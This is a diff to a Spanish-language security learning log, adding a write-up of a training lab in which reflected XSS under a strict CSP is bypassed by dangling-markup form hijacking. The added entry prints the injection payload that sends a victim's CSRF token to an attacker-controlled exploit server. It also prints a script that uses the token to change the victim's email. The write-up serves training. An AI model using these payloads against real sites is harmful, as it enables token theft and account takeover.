@@ -1,8 +1,8 @@
 # Bitácora de Aprendizaje — DevSecOps Lab
 
-## 📍 Estado actual (actualizado: 2026-12-21)
+## 📍 Estado actual (actualizado: 2026-12-23)
 - **Módulo en curso:** XSS ▶️ → siguiente: **CSRF**
-- **Último lab:** DOM XSS in AngularJS expression with angle brackets and double quotes HTML-encoded (12-21)
+- **Último lab:** Reflected XSS protected by very strict CSP, with dangling markup attack (23-12, Expert)
 - **Progreso Fase 1:** SQLi ✅ · Access Control ✅ · Authentication ✅ · JWT ✅ · OAuth ✅ · XSS ▶️ · CSRF · SSRF · XXE
 
 ## 🗂️ Índice
@@ -2095,3 +2095,56 @@ Function → ejecución arbitraria. En Angular sin sandbox (1.6+), game over dir
 Fingerprint (ng-app, versión) + 3 sondas ({{7*7}}, ', <>) dan el contexto y los filtros más rápido que el
 código fuente. {{7*7}} → 49 dio más info que todo el rato leyendo. Leer código (dirigido a sinks) se reserva
 para DOM de lógica (eval / innerHTML / escapeHTML roto), no para esto.
+
+### 2026-12-23 — XSS: CSP + dangling markup / form hijacking
+
+### Lab: Reflected XSS protected by very strict CSP, with dangling markup attack (Expert)
+**Módulo:** XSS · **Tipo:** Reflected + form hijacking · **Contexto:** email reflejado en el value de la <input> de /my-account · **Defensa:** CSP estricta (bloquea scripts Y subrecursos externos)
+
+**Objetivo:** exfiltrar el token CSRF de la víctima y usarlo para cambiar su email a hacker@evil-user.net.
+
+**Por qué no sirve el XSS normal ni el dangling clásico:**
+- La CSP bloquea ejecución de JS → nada de alert/onerror. El objetivo es EXFILTRAR, no ejecutar.
+- La CSP también bloquea subrecursos externos → el dangling clásico (<img src=//atacante?) también muere.
+- La técnica oficial (<base target='> + window.name) dejó de funcionar en Chrome (mitigación), y el bot usa Chrome.
+
+**Técnica que funciona (Community, sin Collaborator): FORM HIJACKING.**
+- El email reflejado va en el value de la <input>; justo después está el <input> del token CSRF.
+- Payload (en ?email=): cierro el form original y abro uno NUEVO con action a mi exploit server:
+    "></form><form action=https://EXPLOIT/exploit><button>Click me</button>
+  → el <input csrf> queda DENTRO de mi form. Al pulsar el botón (GET), el token viaja en la query al exploit server.
+- El vector debe llevar la palabra "Click" para que el bot lo pulse.
+
+**Dos pasos (exploit server de dos fases):**
+  1. Sin ?csrf → redirige a la víctima al lab con el form hijacking.
+  2. Con ?csrf → usa el token para auto-enviar un POST a /my-account/change-email (email=hacker@evil-user.net).
+
+**Body del exploit server:**
+~~~html
+<script>
+const p = new URLSearchParams(location.search);
+if (p.has('csrf')) {
+  const f = document.createElement('form');
+  f.method = 'POST';
+  f.action = 'https://LAB/my-account/change-email';
+  f.innerHTML = '<input name="email" value="hacker@evil-user.net"><input name="csrf" value="'+p.get('csrf')+'">';
+  document.documentElement.appendChild(f);
+  f.submit();
+} else {
+  location = 'https://LAB/my-account?email=[form hijacking url-encoded, action=.../exploit]';
+}
+</script>
+~~~
+
+**Errores/lecciones por el camino:**
+1. Instancias que se regeneran entre días → los IDs cambian. "Sospecha del entorno" (patrón OAuth).
+2. El lab y el exploit server tienen IDs DISTINTOS a propósito; NO forzarlos a coincidir.
+3. El action del form debe apuntar a la MISMA ruta donde se sirve el script (File = /exploit). Si postea a /
+   pero el script está en /exploit → bucle, no dispara el Paso 2.
+4. document.body es null en una página que es solo <script> → usar document.documentElement.appendChild.
+5. El payload va en ?email= de la URL, no en el campo del form (que valida con el @).
+6. El bot tarda en ejecutar toda la cadena → esperar antes de dar algo por fallido.
+
+**Patrón madre:** CSP estricta → no ejecutas, exfiltras. Si el dangling por subrecurso está bloqueado, el
+FORM HIJACKING (cerrar el form y reabrir uno tuyo que captura el token) lo sortea: un envío de formulario no
+es un subrecurso. Y robar un token suele ser el paso 1 de 2 — luego se USA.
